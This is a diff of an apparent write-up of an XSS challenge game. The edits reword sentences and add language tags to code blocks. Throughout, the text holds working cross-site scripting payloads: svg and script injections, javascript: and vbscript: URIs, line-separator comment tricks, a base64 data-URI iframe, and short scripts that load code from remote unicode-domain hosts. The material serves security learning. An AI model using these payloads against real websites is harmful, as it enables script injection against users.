@@ -118,12 +118,12 @@ The shortest solution is (**35 chars**):
 <svg><script>prompt&#40;1)</script>
 ```
 
-In future we will be able to use cool ES6 solutions!
-```
+In the near future we will be able to use neat and sneaky ES6 code in all browsers.
+```html
 <script>eval.call`${'prompt\x281)'}`</script>
 ```
-or more specific
-```
+Or more specificically:
+```html
 <script>prompt.call`${1}`</script>
 ```
  
@@ -302,12 +302,12 @@ function escape(input) {
  
 The following would be a **33 chars** solution:
  
-```
+```javascript
 javascript:prompt(1)#{"action":1}
 ```
 However, it could be shortened for MSIE by using VBScript, which leads us to **29 chars** solution.
  
-```
+```javascript
 vbscript:prompt(1)#{"action":1}
 ```
  
@@ -347,12 +347,13 @@ function escape(input) {
  
 The following is a **34 chars** solution:
  
-```
+```html
 "><svg/a=#"onload='/*#*/prompt(1)'
 ```
 
-**31 chars** IE specific
-```
+**31 chars**, MSIE specific solution:
+
+```html
 "><script x=#"async=#"src="//⒛₨
 ```
 
@@ -376,8 +377,8 @@ There are two challenges to be solved in level 8. The first is to use a valid Ja
 
 **[Paragraph Separator]** - `U+2029`
  
-Injecting [Line Separator] character returns the following output:
-```
+Injecting a [Line Separator] character returns the following output:
+```html
 <script>
 // console.log("
 prompt(1)");
@@ -386,7 +387,7 @@ prompt(1)");
  
 The next challenge here is to comment out `")` associated with `prompt(1)` so that the JavaScript can be executed. However, `/` and `<` are being filtered out. According to the following spec - http://javascript.spec.whatwg.org/#comment-syntax, `-->` could also be used for commenting and this solves the second problem too. This forms the following syntax which indeed solves the challenge:
  
-```
+```html
 <script>
 // console.log("
 prompt(1)
@@ -456,13 +457,13 @@ The following solution, **23 characters** in length, uses the URL trick shown in
 ```
  
 The following is a universal solution for all browsers, requiring **26 characters**:
-```
+```html
 <ſcript/ſrc=//⒕₨></ſcript>
 ```
 
 or using async attribute **23 characters**:
 
-```
+```html
 <ſcript/async/src=//⒛₨>
 ```
 
@@ -527,7 +528,7 @@ function escape(input) {
 
 The following is a **15 character** solution that simply wraps the payload in parenthesis and connects it to the output using the `in` operator. Elegant and simple.
 
-```
+```javascript
 "(prompt(1))in"
 ```
 
@@ -542,11 +543,13 @@ The following is a **15 character** solution that simply wraps the payload in pa
 ### Background Info
 
 It's interesting to note, that the code `"test"(alert(1))` doesn't yield any parsing errors, but only returns a runtime exception. So, technically we can execute invalid code using this trick - and the error is thrown after the actual execution:
+
 ```
 TypeError: string is not a function
 ```
 
 Same story with `alert(1)in"test"`:
+
 ```
 TypeError: Cannot use 'in' operator to search for 'undefined' in test
 ```
@@ -787,13 +790,13 @@ function escape(input) {
  
 The following is a **94 chars** solution for Firefox:
  
-```
+```html
 "><IFRAME/SRC="x:text/html;base64,ICA8U0NSSVBUIC8KU1JDCSA9SFRUUFM6UE1UMS5NTD4JPC9TQ1JJUFQJPD4=
 ```
 
 It is however possible to go even further and create a solution that requires **25 chars** and works on MSIE:
 
-```
+```html
 "><script/async/src="/〳⒛₨
 ```
 
@@ -809,11 +812,11 @@ While the Base64-based bypass was essentially a lot of engineering work, the tru
 
 ## [Level 15]
  
-Like Level 7, also here the input is split into segments separated by the # char.
+Just like in [Level 7], the input is split into segments separated by the # char.
  
 Each segment is stripped to a maximum length of 15 chars, and warped in a `<p>` tag.
  
-The key difference is that unlike Level 7, it's not possible to use the `/*` JS comments, and quotes will be cut due to the "data-comment" attribute which is added to each segment.  
+The key difference is that unlike [Level 7], it's not possible to use the `/*` JS comments, and quotes will be cut due to the "data-comment" attribute which is added to each segment.  
  
 A Trick we can use here, is to use HTML comments `<!--` in a `<svg>` tag to hide the "junk"
  
